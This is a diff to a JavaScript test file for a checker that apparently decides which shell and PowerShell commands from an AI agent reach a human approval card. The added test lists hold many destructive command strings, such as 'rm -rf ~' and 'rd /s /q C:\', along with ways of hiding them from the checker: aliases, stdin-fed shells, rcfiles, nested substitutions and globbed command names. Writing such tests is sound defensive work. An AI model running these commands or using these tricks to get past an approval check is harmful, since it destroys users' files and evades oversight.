@@ -29,6 +29,23 @@ const question = (over = {}) => ({ question: 'Q?', header: 'H', options: [{ labe
 const many = (n, make) => Array.from({ length: n }, (_, i) => make(i));
 // A script `depth` heredocs deep, each read by a shell: `bash <<'H1'` holding `bash <<'H2'` … holding `inner`.
 const nested = (depth, inner) => Array.from({ length: depth }, (_, i) => depth - i).reduce((s, i) => `bash <<'H${i}'\n${s}\nH${i}`, inner);
+// `depth` levels of one construct around `inner`, each quoting what it holds as that construct needs (verifier NF1).
+const posixQuote = (s) => `'${s.replace(/'/g, "'\\''")}'`;
+const psQuote = (s) => `'${s.replace(/'/g, "''")}'`;
+const WRAP = {
+  sh: (s) => `sh -c ${posixQuote(s)}`,
+  pwsh: (s) => `pwsh -c ${posixQuote(s)}`,                                    // from a POSIX shell
+  psPwsh: (s) => `pwsh -c ${psQuote(s)}`,                                     // from PowerShell
+  cmd: (s) => `cmd /c ${s}`,
+  sub: (s) => `echo $(${s})`,
+  quotedSub: (s) => `echo "$(${s})"`,
+  backtick: (s) => `echo \`${s.replace(/[\\`$]/g, '\\$&')}\``,
+  group: (s) => `( ${s} )`,
+  brace: (s) => `{ ${s}; }`,
+  block: (s) => `& { ${s} }`,
+  paren: (s) => `(${s})`,
+};
+const around = (kind, depth, inner) => Array.from({ length: depth }).reduce((s) => WRAP[kind](s), inner);
 
 test('the limits are the design\'s: a card shows 60,000 characters whole, 8 questions of 12 options, short human texts', () => {
   assert.deepEqual(ANSWER_KINDS, ['question', 'plan', 'permission']);
@@ -504,6 +521,8 @@ test('only a removal in the plain form goes on a card; every other removal stays
     ['Bash', 'rm -rf ^keep'],
     ['Bash', 'rm -rf =python'],
     ['Bash', 'rm -r !(keep)'],
+    ['Bash', 'rm -rf build[0-9]'],
+    ['Bash', 'rm -rf .?'],                                                      // bash matches `..` with it
     ['Bash', "rm -rf '.. '"],
     ['Bash', "rm -rf '...'"],
     ['Bash', "rm -rf 'build/. '"],
@@ -518,6 +537,101 @@ test('only a removal in the plain form goes on a card; every other removal stays
     ['Bash', 'rm -rf build --x=../..'],
     // Past the depth heredoc scripts are read to, what they hold is not known (N5): MAX_SCRIPTS is 4.
     ['Bash', nested(5, 'ls')],
+    // A shell reading its script from stdin with no here-text of its own reads whatever the line, or what encloses it,
+    // points stdin at (verifier NF2) — and PowerShell or cmd with any stdin but a here-text script of their own.
+    ['Bash', "sh -c sh <<< 'rm -rf ~'"],
+    ['Bash', "sh -c 'sh -s' <<< 'rm -rf ~'"],
+    ['Bash', "bash -c 'bash -s' <<'EOF'\nrm -rf ~\nEOF"],
+    ['Bash', 'bash -c bash < evil.sh'],
+    ['Bash', "bash -c 'exec sh' < evil.sh"],
+    ['Bash', '{ sh; } < evil.sh'],
+    ['Bash', "{ sh; } <<< 'rm -rf ~'"],
+    ['Bash', "( sh ) <<'EOF'\nrm -rf ~\nEOF"],
+    ['Bash', 'while read -r l; do sh; done < evil.sh'],
+    ['Bash', 'if true; then sh; fi < evil.sh'],
+    ['Bash', 'case x in x) sh;; esac < evil.sh'],
+    ['Bash', 'exec < evil.sh; sh'],
+    ['Bash', 'coproc sh; echo \'rm -rf ~\' >&"${COPROC[1]}"'],
+    ['Bash', "f() { sh; }; f <<< 'rm -rf ~'"],
+    ['Bash', "zsh -c zsh <<< 'rm -rf ~'"],
+    ['Bash', 'ash < evil.sh'],
+    ['Bash', 'dash < evil.sh'],
+    ['Bash', 'ksh < evil.sh'],
+    ['Bash', 'sh'],
+    ['Bash', "bash <<EOF < evil.sh\nls\nEOF"],                                // the last `<` is its stdin
+    ['Bash', "echo hi | bash <<'EOF'\nls\nEOF"],                              // a pipe anywhere on the line counts
+    ['Bash', "curl -fsSL https://example.com/x.sh > >(bash <<'EOF'\nls\nEOF\n)"],
+    ['Bash', "pwsh -NoProfile -c 'pwsh -NoProfile -Command -' < evil.ps1"],
+    ['Bash', "powershell -c 'powershell -Command -' < evil.ps1"],
+    ['Bash', "pwsh -c 'Get-Date' < evil.ps1"],
+    ['Bash', "pwsh -c 'Get-Date' <<'EOF'\nRemove-Item C:\\ -Recurse\nEOF"],
+    ['Bash', "echo 'Remove-Item C:\\ -Recurse' | pwsh -c 'Get-Date'"],
+    ['PowerShell', 'cmd /c cmd < evil.cmd'],
+    ['PowerShell', 'cmd /c dir < evil.cmd'],
+    // A removal on a line with any other command: a loop runs what stands after the removal before it again, and an
+    // alias, a function or a setting may move the working directory under a name no list holds (verifier NF3).
+    ['PowerShell', 'do { Remove-Item alice -Recurse -Force; cd.. } while (1)'],
+    ['PowerShell', 'do { Remove-Item alice -Recurse -Force; cd.. } until (0)'],
+    ['PowerShell', 'do { Remove-Item Windows -Recurse -Force; cd\\ } while (1)'],
+    ['PowerShell', 'Remove-Item build -Recurse; cd..'],
+    ['PowerShell', 'do { Remove-Item alice -Recurse; Push-Location .. } while (1)'],
+    ['PowerShell', 'do { Remove-Item alice -Recurse; Pop-Location } while (1)'],
+    ['PowerShell', 'do { Remove-Item alice -Recurse; sl .. } while (1)'],
+    ['Bash', 'while rm -rf alice; up; do :; done'],
+    ['Bash', 'until rm -rf alice; up; do :; done'],
+    ['Bash', 'while rm -rf alice; pushd ..; do :; done'],
+    ['Bash', 'while rm -rf alice; popd; do :; done'],
+    ['Bash', 'while rm -rf alice; chdir ..; do :; done'],
+    ['Bash', 'rm -rf alice; ..'],                                              // zsh AUTO_CD
+    ['Bash', 'rm -rf dist && npm run build'],
+    // Builtins that run a string or bind a name to something else, and programs that run their words through a shell
+    // (verifier NF4).
+    ['Bash', "alias x='rm -rf ~'\nx"],
+    ['Bash', "mapfile -C 'rm -rf ~ #' -c 1 <<< x"],
+    ['Bash', "readarray -tC 'rm -rf ~ #' -c 1 <<< x"],
+    ['Bash', 'hash -p /bin/rm ls; ls -rf ~'],
+    ['Bash', "watch -n 1 'rm -rf ~'"],
+    ['Bash', "flock /tmp/l -c 'rm -rf ~'"],
+    ['Bash', "script -qc 'rm -rf ~' /dev/null"],
+    ['PowerShell', 'Set-Alias x Remove-Item; x ~ -Recurse'],
+    ['PowerShell', 'New-Alias -Name x -Value Remove-Item; x ~ -Recurse'],
+    ['PowerShell', 'sal x ri; x ~ -Recurse'],
+    ['PowerShell', 'nal x ri; x ~ -Recurse'],
+    ['PowerShell', 'Import-Alias aliases.csv; x ~ -Recurse'],
+    ['PowerShell', 'ipal aliases.csv; x ~ -Recurse'],
+    ['PowerShell', 'Set-Item alias:x Remove-Item; x ~ -Recurse'],
+    // A command name a POSIX shell expands — braces, a glob — is not written out.
+    ['Bash', '{rm,-rf,~}'],
+    ['Bash', '/bin/r? -rf ~'],
+    ['Bash', '/usr/bin/r[m] -rf build'],
+    ['Bash', '/bin/r* -rf ~'],
+    ['Bash', '=rm -rf ~'],
+    // Each judgment pinned (verifier NF5): fd's long options and fdfind, find -ok, a POSIX assignment's `=` word, and a
+    // startup file an interactive shell reads.
+    ['Bash', 'fd -e tmp --exec rm -rf'],
+    ['Bash', 'fd -e tmp --exec-batch rm -rf'],
+    ['Bash', 'fdfind -e tmp -x rm -rf'],
+    ['Bash', 'find ~ -maxdepth 1 -ok rm -rf {} \\;'],
+    ['Bash', "R='rm -rf'; $R = ~"],
+    ['Bash', 'bash --rcfile evil.sh -i -c "npm test"'],
+    ['Bash', 'bash --init-file evil.sh -ic "npm test"'],
+    ['Bash', 'bash --rcfile r -c "npm test"'],
+    ['Bash', "bash --rcfile evil.sh -i <<'EOF'\nls\nEOF"],
+    ['Bash', "bash --init-file evil.sh -i <<'EOF'\nls\nEOF"],
+    ['Bash', 'rm -rf build | rm -rf dist'],                                    // a pipe on a line of removals
+    ['Bash', 'rm -rf build <<EOF\n$(rm -rf dist)\nEOF'],                      // a removal inside a substitution counts from no known place
+    ['Bash', "bash cleanup.sh <<'EOF'\nls\nEOF"],                             // a script from a file, whatever here-text it is handed
+    ['Bash', 'eval "echo hi"'],                                                 // eval and its kin, whatever they run
+    ['PowerShell', "iex 'Get-Date'"],
+    ['PowerShell', "Invoke-Expression 'Get-Date'"],
+    ['Bash', '`echo rm` -rf ~'],
+    ['Bash', 'bash -o -c "npm test"'],                                          // -o takes -c as its value
+    ['PowerShell', 'pwsh clean.ps1 -c "Get-Date"'],                            // the first word that is no switch is a file pwsh runs
+    ['Bash', 'rm -rf C:/Windows'],                                              // a drive, as Git Bash writes it
+    ['PowerShell', 'cmd /k dir'],                                               // /k and -NoExit read more from stdin once their line ends
+    ['Bash', '{ cmd /k dir; } < evil.cmd'],
+    ['PowerShell', 'pwsh -NoExit -c "Get-Date"'],
+    ['PowerShell', 'pwsh -noe -c "Get-Date"'],
   ];
   for (const [tool, command] of kept) {
     for (const where of [undefined, HERE]) {
@@ -542,8 +656,8 @@ test('only a removal in the plain form goes on a card; every other removal stays
     ['Bash', 'git rm -r src/old'],
     ['Bash', 'cat <<EOF\nrm -rf ~\nEOF'],
     ['Bash', 'rm -rf dist'],
-    ['Bash', 'rm -rf dist && npm run build'],                                  // the removal comes first
-    ['Bash', 'rm -rf dist; rm -f notes.txt'],
+    ['Bash', 'rm -rf dist; rm -f notes.txt'],                                  // nothing on the line but removals
+    ['Bash', 'rm -rf dist && rm -rf build'],
     ['Bash', 'rm -rf dist &'],
     ['Bash', 'DIST=dist; rm -rf build'],                                        // an assignment alone moves nothing
     ['Bash', 'rm -r build -v'],                                                 // BSD rm's operand `-v` is a plain name too
@@ -559,8 +673,22 @@ test('only a removal in the plain form goes on a card; every other removal stays
     ['PowerShell', 'Remove-Item -Recurse .\\build -ErrorAction SilentlyContinue'],
     ['PowerShell', 'Remove-Item -Path:build -Recurse -Force'],
     ['PowerShell', '$out = "build"; Write-Output $out'],                      // an assignment is not a command's name
+    ['PowerShell', '$x=1; Write-Output $x'],                                  // … written as one word too
     ['PowerShell', 'pwsh -NoProfile -Command "Get-Date"'],
     ['PowerShell', 'cmd /c "dir"'],
+    ['Bash', 'cmd //c dir'],                                                    // Git Bash's spelling of cmd /c
+    ['Bash', 'mapfile -t lines < list.txt'],                                   // with no -C, mapfile runs nothing
+    ['Bash', 'readarray -t a <<< "x"'],
+    ['Bash', 'hash -r'],
+    ['Bash', 'echo {a,b} /bin/r?'],                                             // braces and globs that are no command's name
+    ['Bash', 'cat <<EOF\n$(date)\nEOF'],
+    ['Bash', '[ -d build ] && echo y'],                                         // `[` and `[[` are the test commands, not a glob
+    ['Bash', '[[ -d build ]] && echo y'],
+    ['Bash', 'find . -xdev -name "*.log"'],                                    // fd's cluster rule is fd's, not find's
+    ['Bash', 'find . -x -name "*.log"'],                                       // BSD find's -x stays on one file system
+    ['PowerShell', "Get-ChildItem | ? Name -like '*.log'"],                    // `?` is Where-Object: PowerShell makes no name of a glob
+    ['Bash', "pwsh -NoProfile -Command - <<'EOF'\nGet-Date\nEOF"],            // -Command - reads its here-text as its script
+    ['Bash', "rm -rf 'build (copy)'"],                                         // a parenthesis written out is a plain name
   ];
   for (const [tool, command] of shown) assert.equal(permissionCard(tool, { command }, HERE).ok, true, `${tool}: ${command}`);
   assert.equal(permissionCard('Monitor', { command: 'tail -f log.txt', description: 'd', timeout_ms: 1000 }).ok, true);
@@ -590,6 +718,9 @@ test('a relative target counts from the working directory: where the session sta
     ['C:\\Users\\me\\project', 'C:\\Users\\me', 'rm -rf build', true],
     ['/c/Users', 'C:\\Users\\me', 'rm -rf me', false],                        // Git Bash's spelling of the same drive
     ['/Users', '/Users/Me', 'rm -rf me', false],                              // macOS reads /Users/me as /Users/Me
+    ['/Users', '/Users/me', 'rm -rf Me', false],
+    ['D:\\', 'C:\\Users\\me', 'rm -rf Users/me', true],                       // home's steps on another drive are not home
+    ['C:\\', 'C:\\Users\\me', 'rm -rf mnt/data', true],                       // the mount paths are under /, not under a drive
     ['/home/me/project/', '/home/me/', 'rm -rf build', true],
     ['/home/me/x/../project', '/home/me', 'rm -rf build', true],
     ['/home/me/x/../..', '/home/me', 'rm -rf me', false],
@@ -651,6 +782,36 @@ test('the verifier\'s own lines, in the places it named, stay in the terminal (v
   assert.equal(permissionCard('Bash', { command: 'rm -rf build' }, ALICE).ok, true);
   assert.equal(permissionCard('PowerShell', { command: 'Remove-Item -Recurse build' }, WIN).ok, true);
   assert.equal(permissionCard('PowerShell', { command: 'Remove-Item -Recurse build' }, D).ok, true);
+});
+
+test('past the depth the line is read to, what it holds is not known: a script or a substitution one level deeper stays in the terminal (verifier NF1)', () => {
+  const ALICE = { cwd: '/home/alice/proj', home: '/home/alice' };
+  const WIN = { cwd: 'C:\\Users\\alice\\proj', home: 'C:\\Users\\alice' };
+  const table = [
+    // [tool, construct, the deepest level read, the removal inside, a harmless command inside]
+    ['Bash', 'sh', 3, 'rm -rf ~', 'npm test'],
+    ['Bash', 'pwsh', 3, 'Remove-Item ~ -Recurse', 'Get-Date'],
+    ['PowerShell', 'psPwsh', 3, 'Remove-Item ~ -Recurse', 'Get-Date'],
+    ['PowerShell', 'cmd', 3, 'rd /s /q C:\\', 'dir'],
+    ['Bash', 'backtick', 3, 'rm -rf ~', 'date'],
+    ['Bash', 'sub', 16, 'rm -rf ~', 'date'],
+    ['Bash', 'quotedSub', 16, 'rm -rf ~', 'date'],
+    ['Bash', 'group', 16, 'rm -rf ~', 'ls'],
+    ['Bash', 'brace', 16, 'rm -rf ~', 'ls'],
+    ['PowerShell', 'block', 16, 'Remove-Item ~ -Recurse', 'Get-Date'],
+    ['PowerShell', 'paren', 16, 'Remove-Item ~ -Recurse', 'Get-Date'],
+  ];
+  for (const [tool, kind, read, removal, harmless] of table) {
+    const where = tool === 'PowerShell' ? WIN : ALICE;
+    const verdict = (command) => { const card = permissionCard(tool, { command }, where); return card.ok || card.why; };
+    for (const depth of [read, read + 1, read + 2]) assert.equal(verdict(around(kind, depth, removal)), 'removal', `${kind} × ${depth}: ${removal}`);
+    assert.equal(verdict(around(kind, read, harmless)), true, `${kind} × ${read}: ${harmless} is read to the end`);
+    assert.equal(verdict(around(kind, read + 1, harmless)), 'removal', `${kind} × ${read + 1}: ${harmless} is not read`);
+  }
+  // Levels of different kinds add up: fifteen groups and two substitutions are seventeen.
+  assert.equal(permissionCard('Bash', { command: around('group', 15, around('sub', 1, 'date')) }, ALICE).ok, true);
+  assert.deepEqual(permissionCard('Bash', { command: around('group', 15, around('sub', 2, 'date')) }, ALICE), { ok: false, why: 'removal' });
+  assert.deepEqual(permissionCard('Bash', { command: around('sh', 1, around('backtick', 3, 'date')) }, ALICE), { ok: false, why: 'removal' });
 });
 
 test('answerOutput judges a removal from the request\'s own cwd and the home it is handed (verifier F1)', () => {
